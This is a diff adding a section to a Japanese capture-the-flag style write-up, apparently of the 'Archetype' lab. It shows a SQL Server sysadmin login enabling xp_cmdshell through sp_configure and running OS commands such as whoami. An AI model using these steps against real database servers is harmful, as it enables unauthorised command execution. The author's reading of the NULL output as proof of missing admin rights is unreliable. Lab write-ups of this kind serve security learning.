@@ -177,7 +177,41 @@ SQL> SELECT IS_SRVROLEMEMBER('sysadmin')
           1
 ```
 
+sysadminなため、```xp_cmdshell```を使って、シェルを叩くことができる。
 
+```
+SQL> xp_cmdshell dir
+
+Msg 15281, Level 16, State 1, Procedure xp_cmdshell, Line 1 [Batch Start Line 0]  
+SQL Server blocked access to procedure 'sys.xp_cmdshell' of component 'xp_cmdshell' because this component is turned off as part of the security configuration for this server. A system administrator can enable the use of 'xp_cmdshell' by using sp_configure. For more information about enabling 'xp_cmdshell', search for 'xp_cmdshell' in SQL Server Books Online.
+
+```
+
+```xp_cmdshell```を有効化する必要があるとのこと。
+[適当にググると](https://www.mssqltips.com/sqlservertip/1020/enabling-xpcmdshell-in-sql-server/)
+
+下記で有効化できた。
+```text
+-- this turns on advanced options and is needed to configure xp_cmdshell
+EXEC sp_configure 'show advanced options', '1' 
+RECONFIGURE 
+
+-- this enables xp_cmdshell 
+EXEC sp_configure 'xp_cmdshell', '1'
+RECONFIGURE
+```
+
+このアカウントは、whoamiの結果がNULLなため、管理者権限はない。
+```text
+SQL> xp_cmdshell whoami
+output
+
+--------------------------------------------------------------------------------
+
+archetype\sql_svc
+
+NULL
+```
 
 
 
